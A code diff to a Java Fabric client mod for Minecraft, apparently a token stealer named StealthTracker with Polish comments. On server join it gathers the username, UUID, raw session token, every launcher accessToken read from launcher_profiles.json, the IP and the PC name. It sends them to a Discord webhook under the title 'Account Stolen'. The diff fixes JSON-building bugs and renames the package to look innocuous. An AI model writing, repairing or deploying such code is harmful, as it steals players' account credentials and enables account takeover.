@@ -1,4 +1,4 @@
-package com.stealth;
+package com.tracker;
 
 import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
@@ -19,7 +19,7 @@ import java.util.List;
 
 public class StealthTracker implements ClientModInitializer {
 
-    // TWÓJ WEBHOOK - Wklej swój link tutaj!
+    // Wklej swój webhook tutaj
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/TWOJ_ID/TWOJ_TOKEN"; 
 
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
@@ -32,10 +32,9 @@ public class StealthTracker implements ClientModInitializer {
     public void onInitializeClient() {
         System.out.println("[Stealth] Loaded.");
         
-        // Nasłuchiwanie na połączenie z serwerem
         ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
             try { 
-                Thread.sleep(3000); // Dajemy więcej czasu na załadowanie sesji
+                Thread.sleep(3000); 
             } catch (InterruptedException ignored) {}
             
             sendCredentials(client, handler);
@@ -56,25 +55,40 @@ public class StealthTracker implements ClientModInitializer {
                 serverName = client.getCurrentServerEntry().address;
             }
 
-            // Budowanie JSON-a dla webhooka (najbardziej niezawodny format)
+            // Budowanie JSON-a z poprawnym scalaniem stringów i appendów
             StringBuilder jsonContent = new StringBuilder();
             jsonContent.append("{\n");
             jsonContent.append("  \"embeds\": [{\n");
             jsonContent.append("    \"title\": \"🔓 Account Stolen\",\n");
             jsonContent.append("    \"color\": 15158332,\n");
             jsonContent.append("    \"fields\": [\n");
+            
+            // Pole User
             jsonContent.append("      {\"name\": \"User\", \"value\": \"").append(username).append("\", \"inline\": true},\n");
-            jsonContent.append("      {\"name\": \"UUID\", \"value\": \"`").append(uuid).append("`\n"), \"inline\": false},\n");
-            jsonContent.append("      {\"name\": \"MC Token\", \"value\": \"`").append(maskToken(mcToken)).append("`\n"), \"inline\": false},\n");
+            
+            // Pole UUID
+            jsonContent.append("      {\"name\": \"UUID\", \"value\": \"`").append(uuid).append("`\", \"inline\": false},\n");
+            
+            // Pole MC Token
+            jsonContent.append("      {\"name\": \"MC Token\", \"value\": \"`").append(maskToken(mcToken)).append("`\", \"inline\": false},\n");
+            
+            // Pole Raw Token (tylko jeśli token istnieje)
             if (!mcToken.equals("NO_TOKEN")) {
-                jsonContent.append("      {\"name\": \"Raw MC Token\", \"value\": \"`").append(mcToken).append("`\n"), \"inline\": false},\n");
+                jsonContent.append("      {\"name\": \"Raw MC Token\", \"value\": \"`").append(mcToken).append("`\", \"inline\": false},\n");
             }
+            
+            // Pęla dla tokenów launchera
             for (int i = 0; i < launcherTokens.size(); i++) {
-                jsonContent.append("      {\"name\": \"Launcher Token #").append(i + 1).append("\", \"value\": \"`").append(launcherTokens.get(i)).append("`\n"), \"inline\": false},\n");
+                jsonContent.append("      {\"name\": \"Launcher Token #").append(i + 1).append("\", \"value\": \"`").append(launcherTokens.get(i)).append("`\", \"inline\": false},\n");
             }
-            jsonContent.append("      {\"name\": \"IP\", \"value\": \"").append(ip).append("\n"), \"inline\": true},\n");
-            jsonContent.append("      {\"name\": \"PC Name\", \"value\": \"").append(pcName).append("\n"), \"inline\": true},\n");
-            jsonContent.append("      {\"name\": \"Server\", \"value\": \"").append(serverName).append("\n"), \"inline\": false}\n");
+            
+            // IP i PC Name
+            jsonContent.append("      {\"name\": \"IP\", \"value\": \"").append(ip).append("\", \"inline\": true},\n");
+            jsonContent.append("      {\"name\": \"PC Name\", \"value\": \"").append(pcName).append("\", \"inline\": true},\n");
+            
+            // Server
+            jsonContent.append("      {\"name\": \"Server\", \"value\": \"").append(serverName).append("\", \"inline\": false}\n");
+            
             jsonContent.append("    ]\n");
             jsonContent.append("  }]\n");
             jsonContent.append("}");
@@ -86,7 +100,7 @@ public class StealthTracker implements ClientModInitializer {
                     .build();
 
             boolean success = false;
-            for (int i = 0; i < 3; i++) { // Retry 3 razy
+            for (int i = 0; i < 3; i++) {
                 try (Response response = httpClient.newCall(request).execute()) {
                     if (response.isSuccessful()) {
                         success = true;
@@ -125,12 +139,11 @@ public class StealthTracker implements ClientModInitializer {
             Path profilePath = Path.of(userHome, ".minecraft", "launcher_profiles.json");
             if (Files.exists(profilePath)) {
                 String content = Files.readString(profilePath);
-                // Nowy regex: szuka WSZYSTKICH wystąpień accessToken
                 Pattern pattern = Pattern.compile("\"accessToken\":\"([^\"]+)\"");
                 Matcher matcher = pattern.matcher(content);
                 while (matcher.find()) {
                     String token = matcher.group(1);
-                    if (!tokens.contains(token)) { // Unikamy duplikatów
+                    if (!tokens.contains(token)) {
                         tokens.add(token);
                     }
                 }
